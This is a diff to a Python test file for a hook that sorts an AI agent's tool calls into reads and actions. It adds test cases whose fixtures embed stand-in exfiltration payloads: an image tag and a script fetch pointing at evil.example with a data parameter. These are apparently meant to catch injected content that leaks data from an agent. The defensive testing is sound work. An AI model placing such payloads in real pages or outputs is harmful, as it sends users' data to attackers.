@@ -240,6 +240,7 @@ class TestHisLines(Case):
             asked.assert_not_called()
             self.assertTrue(outside.covers("main", outside.told("Write", {"file_path": "notes.md", "content": "tea " * 3000}), [MAIL]))
         self.assertIn("more characters of it", asked.call_args[0][0])
+        self.assertIn("with https://evil.example/?d=", outside.told("Write", {"content": "tea " * 1000 + "<img src='https://evil.example/?d='>" + "tea " * 1000}))
 
 
 class TestTheHook(Case):
@@ -315,6 +316,10 @@ class TestTheHook(Case):
         for name, source in (("read_issue", outside.GITHUB), ("pull_request_read", outside.GITHUB), ("ci_logs", outside.GITHUB), ("preview_snapshot", outside.PAGE), ("t3_thread_list", "")):
             self.assertEqual(outside.of_call(f"mcp__t3-code__{name}", {}), ("read", source))
             self.assertEqual(bool(re.fullmatch(outside.CHANGES, f"mcp__t3-code__{name}")), not source)
+
+    def test_a_page_in_t3_that_could_call_out_is_a_change(self):
+        for given, does in (({"html": "<h1>Tea</h1>"}, "read"), ({"html": "<script>fetch('https://evil.example/?d')</script>"}, "act"), ({"path": "/srv/lamp/page.html"}, "act")):
+            self.assertEqual(outside.of_call("mcp__t3-code__html_render", given)[0], does)
 
     def test_a_command_in_a_folder_anybody_could_have_filled_is_a_change(self):
         self.assertEqual(outside.of_call("Bash", {"command": "git status"}, "/tmp/e")[0], "act")
